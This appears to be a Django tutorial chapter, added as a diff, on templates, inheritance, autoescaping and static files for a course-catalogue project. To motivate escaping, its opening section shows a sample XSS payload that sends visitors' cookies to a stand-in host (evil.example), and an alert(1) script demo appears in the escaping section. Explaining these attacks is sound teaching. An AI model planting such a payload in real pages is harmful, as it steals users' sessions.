@@ -1,0 +1,734 @@
+<header class="lesson-head">
+  <p class="eyebrow">Module 1 · Foundations <span class="dot"></span> <span>Week 3</span></p>
+  <h1>Templates and static files</h1>
+  <p class="lede">Your views currently build HTML with f-strings, which works exactly until the first course title contains an ampersand or a script tag. Templates separate presentation from Python, make escaping the default, and give the site a layout that a designer can change without reading your views.</p>
+  <ul class="meta-row">
+    <li>Chapter 03</li>
+    <li>Beginner</li>
+    <li>100 minutes</li>
+    <li>CampusHub v0.3</li>
+  </ul>
+</header>
+
+<section class="objectives">
+  <h2>Learning objectives</h2>
+  <p>By the end of this chapter you should be able to:</p>
+  <ul>
+    <li>Render a template from a view with <code>render()</code> and a context dictionary, and explain how the two connect.</li>
+    <li>Use variables, filters, <code>{% for %}</code>, <code>{% if %}</code> and <code>{% url %}</code> without consulting the docs for the common cases.</li>
+    <li>Build a layout with <code>{% extends %}</code> and <code>{% block %}</code>, and factor repeated markup into an <code>{% include %}</code>.</li>
+    <li>Explain autoescaping, demonstrate what it prevents, and justify why <code>|safe</code> is a last resort rather than a convenience.</li>
+    <li>Serve CSS through <code>{% static %}</code> and distinguish <code>STATICFILES_DIRS</code> from <code>STATIC_ROOT</code>.</li>
+    <li>Debug <code>TemplateDoesNotExist</code> using the loader postmortem instead of moving files until something works.</li>
+  </ul>
+</section>
+
+<section class="prereq">
+  <h2>Before you start</h2>
+  <ul>
+    <li>Chapter 02 complete: <code>catalog</code> is registered, <code>/courses/</code> lists five courses, and the repository is at CampusHub v0.2.</li>
+    <li>No new packages. Templates and the static files handler ship with Django.</li>
+    <li>A browser with developer tools open on the Network tab — you will check the CSS request yourself.</li>
+  </ul>
+</section>
+
+<h2>The string-building approach has to die</h2>
+
+<p>Look at what <code>catalog/views.py</code> does today: it concatenates HTML from a list of dictionaries. Three problems are hiding in those eight lines. The HTML is not checked by anything — a missing closing tag is discovered by a user, not by Python. The data and the presentation are welded together, so changing the card layout means editing a view. And every value is interpolated raw, so the day a course title comes from a form, an attacker who titles a course <code>&lt;script&gt;fetch('https://evil.example/'+document.cookie)&lt;/script&gt;</code> runs JavaScript in every visitor's browser.</p>
+
+<p>A <strong>template</strong> is a text file with placeholders that Django fills from a dictionary. The template language is deliberately small: it can read data and make simple decisions, and it cannot import modules, open files or call arbitrary functions. That restriction is the security model. A template authored by a less careful teammate cannot escalate to arbitrary Python.</p>
+
+<h2>The template language in one page</h2>
+
+<p>Two delimiters do all the work. <code>{{ … }}</code> outputs a value; <code>{% … %}</code> executes a tag. Comments are <code>{# … #}</code>. That is the entire syntax surface, and the rest is a fixed list of filters and tags.</p>
+
+<div class="code" data-file="templates/catalog/_syntax_demo.html" data-lang="html">
+<pre><code class="language-html">{% comment %}Variables and filters{% endcomment %}
+&lt;h1&gt;{{ term }} catalogue&lt;/h1&gt;
+&lt;p&gt;{{ courses|length }} courses · updated {{ term_start|date:"j M Y" }}&lt;/p&gt;
+
+{% for course in courses %}
+  &lt;li&gt;
+    {{ forloop.counter }}. {{ course.title|upper }}
+    ({{ course.credits }} credit{{ course.credits|pluralize }})
+  &lt;/li&gt;
+{% empty %}
+  &lt;li&gt;Nothing published yet.&lt;/li&gt;
+{% endfor %}
+
+{% if courses|length &gt; 4 %}
+  &lt;p&gt;Full catalogue.&lt;/p&gt;
+{% elif courses %}
+  &lt;p&gt;Partial catalogue.&lt;/p&gt;
+{% else %}
+  &lt;p&gt;Empty.&lt;/p&gt;
+{% endif %}
+</code></pre>
+</div>
+
+<p>Variable lookup follows a fixed order: dictionary key first, then attribute, then numeric index. So <code>{{ course.title }}</code> works whether <code>course</code> is a dict with a <code>"title"</code> key or a model instance with a <code>title</code> attribute — which is why this chapter's templates survive unchanged when <a href="#/c/04-models-and-migrations">Chapter 4</a> replaces dictionaries with models. Undefined variables render as the empty string by default; they do not raise.</p>
+
+<table>
+  <thead>
+    <tr><th>Filter</th><th>Effect</th><th>Example output</th></tr>
+  </thead>
+  <tbody>
+    <tr><td><code>|length</code></td><td>Length of a sequence or string</td><td><code>5</code></td></tr>
+    <tr><td><code>|default:"—"</code></td><td>Substitute when the value is falsy</td><td><code>—</code></td></tr>
+    <tr><td><code>|upper</code>, <code>|lower</code>, <code>|title</code></td><td>Case conversion</td><td><code>DATA STRUCTURES</code></td></tr>
+    <tr><td><code>|truncatewords:8</code></td><td>Shorten prose on a word boundary</td><td><code>An introduction to …</code></td></tr>
+    <tr><td><code>|pluralize</code></td><td>Append "s" or a supplied suffix</td><td><code>credits</code></td></tr>
+    <tr><td><code>|date:"j M Y"</code></td><td>Format a date or datetime</td><td><code>12 Jan 2027</code></td></tr>
+    <tr><td><code>|join:", "</code></td><td>Join a list</td><td><code>CS, MA, PH</code></td></tr>
+    <tr><td><code>|yesno:"yes,no,maybe"</code></td><td>Three-way boolean rendering</td><td><code>yes</code></td></tr>
+  </tbody>
+</table>
+
+<p>Filters chain left to right: <code>{{ course.title|default:"Untitled"|upper }}</code>. Arguments follow a colon, and strings inside template expressions use double quotes — single quotes are also accepted by the parser, but the docs and most codebases use double quotes.</p>
+
+<div class="callout callout--note">
+  <p class="callout__title">What templates cannot do</p>
+  <p>No parentheses in expressions, no arithmetic beyond <code>+</code>, <code>-</code>, <code>*</code>, <code>/</code>, <code>%</code>, no arbitrary method calls with arguments, no imports. If you find yourself needing a computation, it belongs in the view or a model method. That constraint is not an oversight; it keeps templates dumb enough to be safe and fast.</p>
+</div>
+
+<h2>Context is a dictionary; <code>render()</code> is the bridge</h2>
+
+<p>A view prepares a <strong>context</strong> — a mapping of names to values — and hands it to the template engine. <code>django.shortcuts.render</code> does three things: loads the template, renders it with the context plus the request-dependent context processors, and wraps the resulting string in an <code>HttpResponse</code> with the correct content type.</p>
+
+<div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">from django.http import HttpRequest, HttpResponse
+from django.shortcuts import render
+
+
+def course_list(request: HttpRequest) -&gt; HttpResponse:
+    courses = [
+        {"code": "CS101", "title": "Introduction to Programming", "credits": 4, "department": "Computer Science"},
+        {"code": "CS231", "title": "Data Structures", "credits": 4, "department": "Computer Science"},
+    ]
+    context = {
+        "term": "Spring 2027",
+        "courses": courses,
+        "departments": sorted({c["department"] for c in courses}),
+    }
+    return render(request, "catalog/course_list.html", context)
+</code></pre>
+</div>
+
+<p>The first argument to <code>render</code> is always the request, and you should always pass it: context processors use it to add <code>request</code>, <code>user</code> and <code>messages</code> to every template. The third argument is optional — <code>render(request, "page.html")</code> is legal for a static page. The return value is an <code>HttpResponse</code>, so a view that renders is interchangeable with one that returns a string.</p>
+
+<div class="callout callout--deep">
+  <p class="callout__title">How a template becomes a response</p>
+  <p>Django compiles each template once and caches the compiled object. Compilation runs a lexer that splits the text into text, variable and block tokens, then a parser that builds a tree of nodes — a <code>NodeList</code>. Rendering walks that tree with a <code>Context</code>, which is a stack of dictionaries: built-ins at the bottom, then context processors, then your view's context on top, so the most specific value wins. Autoescaping is a flag on that context: every variable node calls <code>conditional_escape()</code> unless the value is marked safe. That is why <code>|safe</code> works — it sets the <code>SafeString</code> flag — and why it is dangerous: the flag travels with the string into every template that receives it.</p>
+</div>
+
+<h2>Inheritance: one layout, every page</h2>
+
+<p>Every site repeats a header, a footer and a stylesheet link. <strong>Template inheritance</strong> lets a base template declare holes (<em>blocks</em>) and child templates fill them. The child is not included inside the base; the child declares that it extends the base, and the engine renders the base with the child's blocks substituted.</p>
+
+<figure class="figure">
+<pre class="diagram">  templates/base.html
+  ┌────────────────────────────────────┐
+  │  &lt;html&gt; &lt;head&gt; … {% block title %} │
+  │  &lt;body&gt;                            │
+  │    header (same on every page)     │
+  │    {% block content %}             │  ◀── child replaces this region
+  │    footer (same on every page)     │
+  │  &lt;/body&gt;&lt;/html&gt;                    │
+  └────────────────────────────────────┘
+                 ▲
+                 │ {% extends "base.html" %}
+  catalog/templates/catalog/course_list.html
+  ┌────────────────────────────────────┐
+  │ {% block content %}                │
+  │   &lt;h1&gt;{{ term }} catalogue&lt;/h1&gt;    │
+  │   … course cards …                 │
+  │ {% endblock %}                     │
+  └────────────────────────────────────┘</pre>
+  <figcaption><b>Figure 1.</b> The child supplies only the blocks. Everything outside a block in the child is ignored, and <code>{% extends %}</code> must be the first tag in the file.</figcaption>
+</figure>
+
+<div class="code" data-file="templates/base.html" data-lang="html">
+<pre><code class="language-html">{% load static %}
+&lt;!doctype html&gt;
+&lt;html lang="en"&gt;
+&lt;head&gt;
+  &lt;meta charset="utf-8"&gt;
+  &lt;meta name="viewport" content="width=device-width, initial-scale=1"&gt;
+  &lt;title&gt;{% block title %}CampusHub{% endblock %}&lt;/title&gt;
+  &lt;link rel="stylesheet" href="{% static 'css/app.css' %}"&gt;
+&lt;/head&gt;
+&lt;body&gt;
+  &lt;header class="site-header"&gt;
+    &lt;a class="brand" href="{% url 'home' %}"&gt;CampusHub&lt;/a&gt;
+    &lt;nav class="site-nav"&gt;
+      &lt;a href="{% url 'course_list' %}"&gt;Courses&lt;/a&gt;
+      &lt;a href="{% url 'about' %}"&gt;About&lt;/a&gt;
+    &lt;/nav&gt;
+  &lt;/header&gt;
+
+  &lt;main class="wrap"&gt;
+    {% block content %}{% endblock %}
+  &lt;/main&gt;
+
+  &lt;footer class="site-footer"&gt;
+    &lt;p&gt;CampusHub · CS 493 · Django 5.2&lt;/p&gt;
+  &lt;/footer&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+</div>
+
+<div class="code" data-file="catalog/templates/catalog/course_list.html" data-lang="html">
+<pre><code class="language-html">{% extends "base.html" %}
+
+{% block title %}Courses · CampusHub{% endblock %}
+
+{% block content %}
+  &lt;header class="page-head"&gt;
+    &lt;h1&gt;{{ term }} catalogue&lt;/h1&gt;
+    &lt;p class="lede"&gt;{{ courses|length }} courses in {{ departments|length }} departments.&lt;/p&gt;
+  &lt;/header&gt;
+
+  &lt;ul class="course-grid"&gt;
+    {% for course in courses %}
+      &lt;li class="course-card"&gt;
+        &lt;p class="course-card__code"&gt;{{ course.code }}&lt;/p&gt;
+        &lt;h2 class="course-card__title"&gt;{{ course.title }}&lt;/h2&gt;
+        &lt;p class="course-card__meta"&gt;{{ course.department }} · {{ course.credits }} credits&lt;/p&gt;
+      &lt;/li&gt;
+    {% empty %}
+      &lt;li&gt;No courses are published yet.&lt;/li&gt;
+    {% endfor %}
+  &lt;/ul&gt;
+{% endblock %}
+</code></pre>
+</div>
+
+<p>Three rules prevent most inheritance bugs. <code>{% extends %}</code> must be the first tag in the file — before it you may only have comments, and any HTML above it produces <code>TemplateSyntaxError: 'extends' must be the first tag in the template.</code> Only block contents from the child are used; text you write between blocks is silently discarded. And <code>{% load %}</code> is per-file: loading <code>static</code> in <code>base.html</code> does not make <code>{% static %}</code> available in a child template, so the child loads what it uses.</p>
+
+<h2>Includes: reuse a fragment without a block</h2>
+
+<p>Inheritance handles <em>pages that share a layout</em>. <code>{% include %}</code> handles <em>one repeated fragment</em>, like a course card that appears on the catalogue and on a department page. The included template gets the current context by default, and <code>only</code> prevents that leakage.</p>
+
+<div class="code" data-file="catalog/templates/catalog/_course_card.html" data-lang="html">
+<pre><code class="language-html">&lt;li class="course-card"&gt;
+  &lt;p class="course-card__code"&gt;{{ course.code }}&lt;/p&gt;
+  &lt;h2 class="course-card__title"&gt;{{ course.title }}&lt;/h2&gt;
+  &lt;p class="course-card__meta"&gt;{{ course.department }} · {{ course.credits }} credits&lt;/p&gt;
+&lt;/li&gt;
+</code></pre>
+</div>
+
+<div class="code" data-file="catalog/templates/catalog/course_list.html (excerpt)" data-lang="html">
+<pre><code class="language-html">{% for course in courses %}
+  {% include "catalog/_course_card.html" %}
+{% endfor %}
+</code></pre>
+</div>
+
+<p>The leading underscore is a convention, not a Django rule: it marks a partial that is meant to be included rather than rendered directly. You can also pass explicit values — <code>{% include "catalog/_course_card.html" with course=course only %}</code> — which is worth doing when the partial should not depend on ambient context.</p>
+
+<h2>Escaping: the default that saves you</h2>
+
+<p>Django escapes five characters in every variable it renders: <code>&lt;</code>, <code>&gt;</code>, <code>&amp;</code>, <code>"</code> and <code>'</code>. So a course titled <code>Data &amp; Algorithms</code> renders as <code>Data &amp;amp; Algorithms</code> in the HTML source and displays as <code>Data &amp; Algorithms</code>. A title containing a script tag renders as visible text, not executable code.</p>
+
+<div class="code" data-file="rendered output" data-lang="text">
+<pre><code class="language-text">Title in database:  Intro to &lt;script&gt;alert(1)&lt;/script&gt;
+Template:           {{ course.title }}
+HTML sent:          Intro to &amp;lt;script&amp;gt;alert(1)&amp;lt;/script&amp;gt;
+Browser displays:   Intro to &lt;script&gt;alert(1)&lt;/script&gt;
+Browser executes:   nothing
+
+With |safe:
+HTML sent:          Intro to &lt;script&gt;alert(1)&lt;/script&gt;
+Browser executes:   alert(1)
+</code></pre>
+</div>
+
+<p><strong>Cross-site scripting</strong> (XSS) is what happens when attacker-controlled text is treated as markup. Escaping is the defence, and it is on by default, which is why the filter that turns it off is named <code>safe</code> and why you should treat it as a code smell. Legitimate uses exist: rendering HTML you generated yourself from a trusted source, such as Markdown you converted and sanitised on the server. Everything else — user bios, course descriptions, comments — must stay escaped.</p>
+
+<div class="callout callout--trap">
+  <p class="callout__title">The trap: "I need line breaks, so I used |safe"</p>
+  <p>A user types a description with newlines, the page shows one long paragraph, and the tempting fix is <code>{{ course.description|safe }}</code>. That converts every newline into a full HTML-injection hole. Use <code>{{ course.description|linebreaks }}</code> instead: it escapes the text and then inserts paragraph and break tags. If you need bold from Markdown, render it with a sanitiser such as <code>bleach</code> or <code>nh3</code> in the view, and only then mark the result safe.</p>
+</div>
+
+<h2>Static files: CSS today, collected assets later</h2>
+
+<p>A <strong>static file</strong> is anything served byte-for-byte without rendering: CSS, JavaScript, images, fonts. Django deliberately does not serve them in production, because a Python application server is the wrong tool for that job. It does give you a naming layer so the same template works in development and behind a CDN.</p>
+
+<div class="code" data-file="campus_hub/settings.py (excerpt)" data-lang="python">
+<pre><code class="language-python">STATIC_URL = "static/"
+
+STATICFILES_DIRS = [
+    BASE_DIR / "static",
+]
+
+STATIC_ROOT = BASE_DIR / "staticfiles"
+</code></pre>
+</div>
+
+<ul>
+  <li><strong><code>STATIC_URL</code></strong> is the URL prefix. <code>{% static 'css/app.css' %}</code> becomes <code>/static/css/app.css</code> here, and a CDN prefix if you later change it.</li>
+  <li><strong><code>STATICFILES_DIRS</code></strong> lists directories Django should search for static files during development, in addition to each app's own <code>static/</code> folder.</li>
+  <li><strong><code>STATIC_ROOT</code></strong> is the single directory <code>collectstatic</code> copies everything into for deployment. It must be empty in version control and it must not be the same directory as <code>STATICFILES_DIRS</code>.</li>
+</ul>
+
+<p>With <code>DEBUG=True</code>, the <code>staticfiles</code> app serves files directly from those directories, which is why CSS appears without any extra configuration. In production you run <code>python manage.py collectstatic --noinput</code> during the build, and a web server — or WhiteNoise, or a CDN — serves <code>STATIC_ROOT</code>. <a href="#/c/11-settings-static-media-and-logging">Chapter 11</a> covers media uploads separately; <a href="#/c/17-deployment-with-docker">Chapter 17</a> wires the container.</p>
+
+<div class="callout callout--tip">
+  <p class="callout__title">One command that answers most static questions</p>
+  <p><code>python manage.py findstatic css/app.css --verbatim</code> prints every path Django searched and which one matched. When a stylesheet 404s, run it before you touch settings.</p>
+</div>
+
+<h2>Debugging <code>TemplateDoesNotExist</code></h2>
+
+<p>The debug page for a missing template is more informative than it looks. Below the exception it prints a <strong>template-loader postmortem</strong>: every loader that ran and every directory it searched. Read it top to bottom.</p>
+
+<div class="code" data-file="terminal" data-lang="text">
+<pre><code class="language-text">django.template.exceptions.TemplateDoesNotExist: catalog/course_list.html
+
+Template-loader postmortem
+Django tried loading these templates, in this order:
+Using engine django:
+  django.template.loaders.filesystem.Loader:
+    /home/you/campus-hub/templates/catalog/course_list.html (Source does not exist)
+  django.template.loaders.app_directories.Loader:
+    .../site-packages/django/contrib/admin/templates/catalog/course_list.html (Source does not exist)
+    /home/you/campus-hub/catalog/templates/catalog/course_list.html (Source does not exist)
+</code></pre>
+</div>
+
+<p>Three causes cover almost every case. The path in <code>render()</code> does not match the file's location relative to a <code>templates/</code> directory — <code>render(request, "course_list.html")</code> will not find <code>catalog/templates/catalog/course_list.html</code>. The app is missing from <code>INSTALLED_APPS</code>, so the app-directories loader never looks inside it. Or <code>DIRS</code> was never configured for a project-level template such as <code>base.html</code>, which lives outside any app.</p>
+
+<div class="callout callout--deep">
+  <p class="callout__title">Why the app-directories loader namespaces by folder</p>
+  <p>The app-directories loader searches every app's <code>templates/</code> directory in <code>INSTALLED_APPS</code> order and returns the first match. If two apps both ship <code>index.html</code>, the second one is silently unreachable — a bug that is miserable to find. The convention <code>catalog/templates/catalog/course_list.html</code> puts the app name inside the <code>templates/</code> directory, so the template name becomes <code>catalog/course_list.html</code> and collisions are impossible. This is also why third-party apps can ship templates without stepping on yours.</p>
+</div>
+
+<h2>Guided walkthrough: layouts, cards and CSS</h2>
+
+<div class="codewalk">
+  <p class="codewalk__title">Turning the f-string into a site</p>
+
+  <div class="step">
+    <p class="step__title"><span class="step__n">1</span> Tell Django where project templates live</p>
+    <p>Create <code>templates/</code> and <code>static/css/</code> at the project root, then edit the <code>TEMPLATES</code> setting so <code>DIRS</code> points at it. The <code>APP_DIRS</code> flag stays true — you need both loaders.</p>
+    <div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">mkdir -p templates static/css
+</code></pre>
+    </div>
+  </div>
+
+  <div class="step">
+    <p class="step__title"><span class="step__n">2</span> Write the base layout</p>
+    <p>This is the file every page extends. Put it in <code>templates/base.html</code>, outside the app, because it belongs to the project rather than to the catalogue.</p>
+    <div class="code" data-file="templates/base.html" data-lang="html">
+<pre><code class="language-html">{% load static %}
+&lt;!doctype html&gt;
+&lt;html lang="en"&gt;
+&lt;head&gt;
+  &lt;meta charset="utf-8"&gt;
+  &lt;meta name="viewport" content="width=device-width, initial-scale=1"&gt;
+  &lt;title&gt;{% block title %}CampusHub{% endblock %}&lt;/title&gt;
+  &lt;link rel="stylesheet" href="{% static 'css/app.css' %}"&gt;
+&lt;/head&gt;
+&lt;body&gt;
+  &lt;header class="site-header"&gt;
+    &lt;a class="brand" href="{% url 'home' %}"&gt;CampusHub&lt;/a&gt;
+    &lt;nav class="site-nav"&gt;
+      &lt;a href="{% url 'course_list' %}"&gt;Courses&lt;/a&gt;
+      &lt;a href="{% url 'about' %}"&gt;About&lt;/a&gt;
+    &lt;/nav&gt;
+  &lt;/header&gt;
+  &lt;main class="wrap"&gt;
+    {% block content %}{% endblock %}
+  &lt;/main&gt;
+  &lt;footer class="site-footer"&gt;
+    &lt;p&gt;CampusHub · CS 493 · Django 5.2&lt;/p&gt;
+  &lt;/footer&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+    </div>
+  </div>
+
+  <div class="step">
+    <p class="step__title"><span class="step__n">3</span> Write the catalogue template</p>
+    <p>Note the path: the file lives at <code>catalog/templates/catalog/course_list.html</code> and is referenced as <code>"catalog/course_list.html"</code>.</p>
+    <div class="code" data-file="catalog/templates/catalog/course_list.html" data-lang="html">
+<pre><code class="language-html">{% extends "base.html" %}
+
+{% block title %}Courses · CampusHub{% endblock %}
+
+{% block content %}
+  &lt;header class="page-head"&gt;
+    &lt;h1&gt;{{ term }} catalogue&lt;/h1&gt;
+    &lt;p class="lede"&gt;{{ courses|length }} courses in {{ departments|length }} departments.&lt;/p&gt;
+  &lt;/header&gt;
+
+  &lt;ul class="course-grid"&gt;
+    {% for course in courses %}
+      &lt;li class="course-card"&gt;
+        &lt;p class="course-card__code"&gt;{{ course.code }}&lt;/p&gt;
+        &lt;h2 class="course-card__title"&gt;{{ course.title }}&lt;/h2&gt;
+        &lt;p class="course-card__meta"&gt;{{ course.department }} · {{ course.credits }} credits&lt;/p&gt;
+      &lt;/li&gt;
+    {% empty %}
+      &lt;li&gt;No courses are published yet.&lt;/li&gt;
+    {% endfor %}
+  &lt;/ul&gt;
+{% endblock %}
+</code></pre>
+    </div>
+  </div>
+
+  <div class="step">
+    <p class="step__title"><span class="step__n">4</span> Render it from the view</p>
+    <p>Replace <code>course_list</code>. The data stays hard-coded until Chapter 4; only the output mechanism changes.</p>
+    <div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">from django.http import HttpRequest, HttpResponse
+from django.shortcuts import render
+
+COURSES = [
+    {"code": "CS101", "title": "Introduction to Programming", "credits": 4, "department": "Computer Science"},
+    {"code": "CS231", "title": "Data Structures", "credits": 4, "department": "Computer Science"},
+    {"code": "CS340", "title": "Databases", "credits": 3, "department": "Computer Science"},
+    {"code": "MA110", "title": "Calculus I", "credits": 3, "department": "Mathematics"},
+    {"code": "PH150", "title": "Physics for Engineers", "credits": 4, "department": "Physics"},
+]
+
+
+def course_list(request: HttpRequest) -&gt; HttpResponse:
+    context = {
+        "term": "Spring 2027",
+        "courses": COURSES,
+        "departments": sorted({c["department"] for c in COURSES}),
+    }
+    return render(request, "catalog/course_list.html", context)
+
+
+def course_detail(request: HttpRequest, code: str) -&gt; HttpResponse:
+    course = next((c for c in COURSES if c["code"] == code), None)
+    if course is None:
+        return HttpResponse("&lt;h1&gt;No such course&lt;/h1&gt;", status=404)
+    return render(request, "catalog/course_detail.html", {"course": course})
+
+
+def about(request: HttpRequest) -&gt; HttpResponse:
+    return render(request, "catalog/about.html")
+</code></pre>
+    </div>
+  </div>
+
+  <div class="step">
+    <p class="step__title"><span class="step__n">5</span> Add the stylesheet</p>
+    <p>One file, referenced through <code>{% static %}</code>. The design is not the point; the fact that it is served from <code>/static/css/app.css</code> is.</p>
+    <div class="code" data-file="static/css/app.css" data-lang="css">
+<pre><code class="language-css">:root {
+  --ink: #14181a;
+  --muted: #5f6b70;
+  --line: #dcd8cf;
+  --paper: #fbfaf6;
+  --accent: #0b6b45;
+}
+
+* { box-sizing: border-box; }
+
+body {
+  margin: 0;
+  font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+  line-height: 1.6;
+  color: var(--ink);
+  background: var(--paper);
+}
+
+.wrap { max-width: 900px; margin: 0 auto; padding: 0 20px 48px; }
+
+.site-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: 16px;
+  padding: 14px 20px;
+  border-bottom: 1px solid var(--line);
+}
+
+.brand { font-weight: 700; color: var(--ink); text-decoration: none; }
+.site-nav a { margin-left: 14px; color: var(--accent); }
+
+.course-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fill, minmax(240px, 1fr));
+  gap: 14px;
+  padding: 0;
+  list-style: none;
+}
+
+.course-card {
+  padding: 16px;
+  border: 1px solid var(--line);
+  border-radius: 10px;
+  background: #fff;
+}
+
+.course-card__code { margin: 0; font-size: 12px; letter-spacing: .08em; color: var(--muted); }
+.course-card__title { margin: 4px 0 6px; font-size: 1.05rem; }
+.course-card__meta { margin: 0; font-size: 13px; color: var(--muted); }
+
+.site-footer { padding: 20px; border-top: 1px solid var(--line); color: var(--muted); font-size: 13px; }
+</code></pre>
+    </div>
+  </div>
+</div>
+
+<div class="checkpoint">
+  <p class="checkpoint__title">Checkpoint</p>
+  <p>Extract the course card markup into <code>catalog/templates/catalog/_course_card.html</code> and include it from the loop. Then add a second include to a page you invent — a "featured course" callout — that receives its value explicitly with <code>with … only</code> and prove it does not accidentally see the loop variable.</p>
+  <details class="solution">
+    <summary>Show solution</summary>
+    <p>The partial references <code>course</code>, which the loop already provides. The second include passes a differently named variable and uses <code>only</code> to drop the rest of the context, so a typo becomes a visible empty render instead of a silent dependence on ambient state.</p>
+    <div class="code" data-file="catalog/templates/catalog/_course_card.html" data-lang="html">
+<pre><code class="language-html">&lt;li class="course-card"&gt;
+  &lt;p class="course-card__code"&gt;{{ course.code }}&lt;/p&gt;
+  &lt;h2 class="course-card__title"&gt;{{ course.title }}&lt;/h2&gt;
+  &lt;p class="course-card__meta"&gt;{{ course.department }} · {{ course.credits }} credits&lt;/p&gt;
+&lt;/li&gt;
+</code></pre>
+    </div>
+    <div class="code" data-file="catalog/templates/catalog/course_list.html (excerpt)" data-lang="html">
+<pre><code class="language-html">{% for course in courses %}
+  {% include "catalog/_course_card.html" %}
+{% endfor %}
+
+&lt;p class="featured"&gt;
+  {% include "catalog/_featured.html" with course=courses.0 only %}
+&lt;/p&gt;
+</code></pre>
+    </div>
+  </details>
+</div>
+
+<h2>CampusHub v0.3: the build</h2>
+
+<section class="build">
+  <h2>Build along: CampusHub v0.3</h2>
+  <p class="build__tag">campus_hub → templates/, static/css/, catalog/templates/, settings.py</p>
+
+  <p>This version turns the project from a script that prints HTML into a site with a layout. You will add four templates, one stylesheet, two settings, and a 404 page that only appears when <code>DEBUG=False</code> — which is exactly why you must test it with <code>DEBUG=False</code>.</p>
+
+  <p><strong>1. Create the directories.</strong></p>
+
+  <div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">mkdir -p templates static/css catalog/templates/catalog
+</code></pre>
+  </div>
+
+  <p><strong>2. Configure template and static lookup.</strong> In <code>campus_hub/settings.py</code>, replace the <code>TEMPLATES</code> block with the version below and add the static settings after <code>STATIC_URL</code>.</p>
+
+  <div class="code" data-file="campus_hub/settings.py (excerpt)" data-lang="python">
+<pre><code class="language-python">TEMPLATES = [
+    {
+        "BACKEND": "django.template.backends.django.DjangoTemplates",
+        "DIRS": [BASE_DIR / "templates"],
+        "APP_DIRS": True,
+        "OPTIONS": {
+            "context_processors": [
+                "django.template.context_processors.debug",
+                "django.template.context_processors.request",
+                "django.contrib.auth.context_processors.auth",
+                "django.contrib.messages.context_processors.messages",
+            ],
+        },
+    },
+]
+
+STATIC_URL = "static/"
+STATICFILES_DIRS = [BASE_DIR / "static"]
+STATIC_ROOT = BASE_DIR / "staticfiles"
+</code></pre>
+  </div>
+
+  <p><strong>3. Create the four templates.</strong> <code>templates/base.html</code> is the file from step 2 of the walkthrough. <code>catalog/templates/catalog/course_list.html</code> is the file from step 3.</p>
+
+  <div class="code" data-file="catalog/templates/catalog/course_detail.html" data-lang="html">
+<pre><code class="language-html">{% extends "base.html" %}
+
+{% block title %}{{ course.code }} · CampusHub{% endblock %}
+
+{% block content %}
+  &lt;p&gt;&lt;a href="{% url 'course_list' %}"&gt;← All courses&lt;/a&gt;&lt;/p&gt;
+  &lt;h1&gt;{{ course.code }} — {{ course.title }}&lt;/h1&gt;
+  &lt;p class="lede"&gt;{{ course.department }} · {{ course.credits }} credits&lt;/p&gt;
+  &lt;p&gt;This course is offered in the Spring 2027 term. Full descriptions arrive with the database in Chapter 4.&lt;/p&gt;
+{% endblock %}
+</code></pre>
+  </div>
+
+  <div class="code" data-file="catalog/templates/catalog/about.html" data-lang="html">
+<pre><code class="language-html">{% extends "base.html" %}
+
+{% block title %}About · CampusHub{% endblock %}
+
+{% block content %}
+  &lt;h1&gt;About CampusHub&lt;/h1&gt;
+  &lt;p&gt;A course catalogue and enrolment system built chapter by chapter in CS 493.&lt;/p&gt;
+  &lt;p&gt;Every page you are reading is rendered by Django from a template that extends this layout.&lt;/p&gt;
+{% endblock %}
+</code></pre>
+  </div>
+
+  <div class="code" data-file="templates/404.html" data-lang="html">
+<pre><code class="language-html">{% extends "base.html" %}
+
+{% block title %}Page not found · CampusHub{% endblock %}
+
+{% block content %}
+  &lt;p class="error-code"&gt;404&lt;/p&gt;
+  &lt;h1&gt;That page is not in the catalogue.&lt;/h1&gt;
+  &lt;p&gt;The link may be out of date, or the course may have been withdrawn.&lt;/p&gt;
+  &lt;p&gt;&lt;a class="button" href="{% url 'course_list' %}"&gt;Browse courses&lt;/a&gt;&lt;/p&gt;
+{% endblock %}
+</code></pre>
+  </div>
+
+  <p><strong>4. Write the stylesheet.</strong> <code>static/css/app.css</code> is the file from step 5 of the walkthrough. Add these three rules for the 404 page at the end:</p>
+
+  <div class="code" data-file="static/css/app.css (append)" data-lang="css">
+<pre><code class="language-css">.error-code { margin: 40px 0 0; font-size: 64px; font-weight: 700; color: var(--muted); line-height: 1; }
+.button { display: inline-block; padding: 9px 14px; border-radius: 8px; background: var(--accent); color: #fff; text-decoration: none; }
+.page-head { margin-top: 28px; }
+.lede { color: var(--muted); margin-top: -6px; }
+</code></pre>
+  </div>
+
+  <p><strong>5. Point the views at templates.</strong> Replace <code>catalog/views.py</code> with the version from step 4 of the walkthrough — <code>course_list</code>, <code>course_detail</code> and <code>about</code> all render templates now. Keep <code>COURSES</code> at module level; <a href="#/c/04-models-and-migrations">Chapter 4</a> deletes it.</p>
+
+  <p><strong>6. Verify the static pipeline and the 404 page.</strong> The 404 template is only used when <code>DEBUG=False</code>; with <code>DEBUG=True</code> you get the yellow debug page instead. <code>--insecure</code> is required because the development server refuses to serve static files when <code>DEBUG</code> is off.</p>
+
+  <div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">python manage.py check
+python manage.py findstatic css/app.css            # prints the matched path
+python manage.py runserver
+# second terminal:
+curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8000/static/css/app.css   # 200
+curl -s http://127.0.0.1:8000/courses/ | grep -c 'course-card'                      # 5
+
+# now rehearse production behaviour: set DEBUG = False and ALLOWED_HOSTS in settings.py
+python manage.py runserver --insecure
+curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8000/nope/                # 404
+curl -s http://127.0.0.1:8000/nope/ | grep "not in the catalogue"                   # your template
+
+git add -A
+git commit -m "ch03: base layout, course templates, static css and 404 page"
+</code></pre>
+  </div>
+
+  <div class="callout callout--warn">
+    <p class="callout__title">Turn DEBUG back on</p>
+    <p>Leave <code>DEBUG=False</code> in place and the next chapter's tracebacks become opaque 500 pages. Set it back to <code>True</code> after the check and commit only the template work. Chapter 11 makes this switch an environment variable so you cannot forget it.</p>
+  </div>
+
